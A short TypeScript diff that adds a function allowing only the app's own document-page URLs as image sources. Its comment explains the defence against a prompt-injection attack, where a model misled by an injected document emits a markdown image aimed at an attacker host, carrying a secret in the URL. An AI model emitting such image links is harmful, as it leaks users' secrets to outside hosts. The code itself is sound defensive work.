@@ -74,3 +74,13 @@ export function errorMessage(e: unknown): string {
   if (e instanceof Error) return e.message;
   return String(e);
 }
+
+/**
+ * Only images served by Steward itself (document pages, re-authorized on every fetch).
+ * Answers are model output, and a model steered by an injected document could otherwise emit
+ * `![](https://attacker/?d=<secret>)`, which the browser would fetch on render, no click needed.
+ * The server's CSP (`img-src 'self'`) blocks the same thing a second time.
+ */
+export function isSafeImageSrc(src: unknown): src is string {
+  return typeof src === 'string' && src.startsWith('/api/docs/pages/') && !src.includes('..');
+}
